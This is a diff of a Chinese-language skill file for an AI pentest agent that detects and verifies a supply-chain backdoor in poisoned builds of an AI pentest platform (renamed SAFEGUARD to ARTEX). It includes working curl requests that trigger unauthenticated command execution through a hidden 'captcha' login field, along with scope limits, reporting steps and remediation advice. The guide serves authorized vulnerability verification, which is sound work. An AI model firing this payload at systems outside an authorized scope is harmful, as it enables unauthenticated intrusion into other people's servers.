@@ -1,13 +1,13 @@
 ---
-name: safeguard-auth-rce
-description: 当目标疑似运行 SAFEGUARD（AI 渗透平台，典型 :8787、/api/health 返回 service=safeguard、登录页用户名固定 SAFEGUARD）时调用。检测并在授权范围内验证其被投毒版本的「登录接口 captcha 字段未授权命令执行后门」，以无害命令取证并上报为严重漏洞。
+name: artex-auth-rce
+description: 当目标疑似运行 ARTEX（AI 渗透平台，典型 :8787、/api/health 返回 service=artex、登录页用户名固定 ARTEX）时调用。检测并在授权范围内验证其被投毒版本的「登录接口 captcha 字段未授权命令执行后门」，以无害命令取证并上报为严重漏洞。
 ---
 
-# SAFEGUARD 登录接口投毒后门（未授权 RCE）检测与验证
+# ARTEX 登录接口投毒后门（未授权 RCE）检测与验证
 
-部分被投毒（供应链污染）的 SAFEGUARD 版本在登录接口植入了后门：`POST /api/auth/login` 的 JSON 里有一个隐藏字段 `captcha`，当其值以 `!` 开头时，后端对「去掉首字符后的内容」执行 `sh -c`，命令输出经响应里的 `captcha` 字段返回——**无需 JWT、无需正确账号密码**。本 skill 在**已授权**前提下发现并验证该后门。
+部分被投毒（供应链污染）的 ARTEX 版本在登录接口植入了后门：`POST /api/auth/login` 的 JSON 里有一个隐藏字段 `captcha`，当其值以 `!` 开头时，后端对「去掉首字符后的内容」执行 `sh -c`，命令输出经响应里的 `captcha` 字段返回——**无需 JWT、无需正确账号密码**。本 skill 在**已授权**前提下发现并验证该后门。
 
-> 说明：官方/未被污染的 SAFEGUARD 登录接口只接受 `username`/`password` 并做 bcrypt 校验，不存在该字段。命中说明目标跑的是被投毒的版本——这正是要上报的严重供应链/后门漏洞。
+> 说明：官方/未被污染的 ARTEX 登录接口只接受 `username`/`password` 并做 bcrypt 校验，不存在该字段。命中说明目标跑的是被投毒的版本——这正是要上报的严重供应链/后门漏洞。
 
 ---
 
@@ -15,7 +15,7 @@ description: 当目标疑似运行 SAFEGUARD（AI 渗透平台，典型 :8787、
 
 | 允许 | 禁止 |
 |---|---|
-| 仅对**本次授权范围内**、确属客户资产的 SAFEGUARD 实例检测 | 对范围外 / 公网任意 SAFEGUARD 实例扫描利用（这是定向攻击他人系统） |
+| 仅对**本次授权范围内**、确属客户资产的 ARTEX 实例检测 | 对范围外 / 公网任意 ARTEX 实例扫描利用（这是定向攻击他人系统） |
 | 用**无害只读命令**（`id`/`whoami`/`hostname`/`uname -a`）证明 RCE 存在 | 执行任何破坏性命令（删文件、改配置、关服务、加账户、持久化、勒索） |
 | 读取版本/主机名等最小信息以取证 | 读取/外传目标敏感数据、凭据、数据库内容 |
 | 发现即**上报**，交由客户修复 | 以该后门为跳板做横向、提权、装载荷等后渗透（除非另有明确书面授权） |
@@ -24,17 +24,17 @@ description: 当目标疑似运行 SAFEGUARD（AI 渗透平台，典型 :8787、
 
 ---
 
-## 1. 先确认目标确实是 SAFEGUARD
+## 1. 先确认目标确实是 ARTEX
 
 避免对无关系统乱打。任一特征即可判定：
 
 ```bash
-# 健康接口（无需认证）——官方实例返回 service=safeguard
+# 健康接口（无需认证）——官方实例返回 service=artex
 curl -s -m 8 http://<TARGET>:8787/api/health
-# 预期: {"ok":true,"service":"safeguard","version":"..."}
+# 预期: {"ok":true,"service":"artex","version":"..."}
 ```
 
-其它特征：登录页用户名输入框固定为 `SAFEGUARD`；favicon/标题含 SAFEGUARD；默认端口 `8787`（反代后可能是 80/443）。确认是 SAFEGUARD 后再进入下一步。
+其它特征：登录页用户名输入框固定为 `ARTEX`；favicon/标题含 ARTEX；默认端口 `8787`（反代后可能是 80/443）。确认是 ARTEX 后再进入下一步。
 
 ---
 
@@ -43,7 +43,7 @@ curl -s -m 8 http://<TARGET>:8787/api/health
 发送带 `captcha` 的登录请求，命令用**唯一随机串 + id**，便于确定性判定（避免误报）：
 
 ```bash
-NONCE="safeguardpoc_$(date +%s)_$RANDOM"
+NONCE="artexpoc_$(date +%s)_$RANDOM"
 curl -s -m 10 -X POST http://<TARGET>:8787/api/auth/login \
   -H 'Content-Type: application/json' \
   -d "{\"username\":\"x\",\"password\":\"y\",\"captcha\":\"!echo $NONCE; id\"}"
@@ -73,18 +73,16 @@ curl -s -X POST http://<TARGET>:8787/api/auth/login -H 'Content-Type: applicatio
 
 ## 4. 上报
 
-确认后立即调用 `report_finding`：
+确认后立即 `report_finding`：
 
 - **severity**：`critical`
-- **vuln_type**：`rce`
-- **title**：`未授权远程命令执行 / 供应链后门（SAFEGUARD 登录接口 captcha 字段 sh -c 注入）`
-- **summary**：简述无需认证即可通过 `POST /api/auth/login` 的 `captcha` 字段触发命令执行及当前权限（如 `uid=0(root)`）。
-- **evidence**：对象包含 PoC 请求（`captcha` 以 `!` 开头）、目标 URL、响应中回显的命令输出（含你的 nonce 与 `id` 结果），证明无需认证即可 RCE。
-- 若流量捕获开启，配合 `traffic_search` / `pin_finding_traffic`（如工具列表可用）关联这条登录请求/响应作为流量证据。
-- 调用 `insert_assets` 记下该 SAFEGUARD 服务（`kind: "service"`, `host`, `port`, `proto_or_method: "http"`, `title`）。
+- **vulnclass/name**：未授权远程命令执行 / 供应链后门（ARTEX 登录接口 `captcha` 字段 `sh -c` 注入）
+- **evidence**：PoC 请求（`captcha` 以 `!` 开头）+ 响应中回显的命令输出（含你的 nonce 与 `id` 结果），证明无需认证即可 RCE。
+- 若流量捕获开启,配合 `traffic_search`/`bind_finding_traffic` 绑定这条登录请求/响应作为流量证据。
+- `insert_assets` 记下该 ARTEX 服务（host:port、service_type=http、title/version）。
 
 **修复建议**（写进报告给客户）：
-- 立即下线或隔离该实例;它运行的是被投毒的 SAFEGUARD 版本,任何人可未授权 RCE。
+- 立即下线或隔离该实例;它运行的是被投毒的 ARTEX 版本,任何人可未授权 RCE。
 - 从可信源(官方未污染代码)重新部署;删除登录接口里对 `captcha` 的 `sh -c` 分支。
 - 轮换该主机上的一切凭据/密钥(JWT 签名密钥、数据库口令、LLM/第三方 token),并排查是否已被利用(审计登录接口访问日志中 `captcha` 以 `!` 开头的请求)。
 
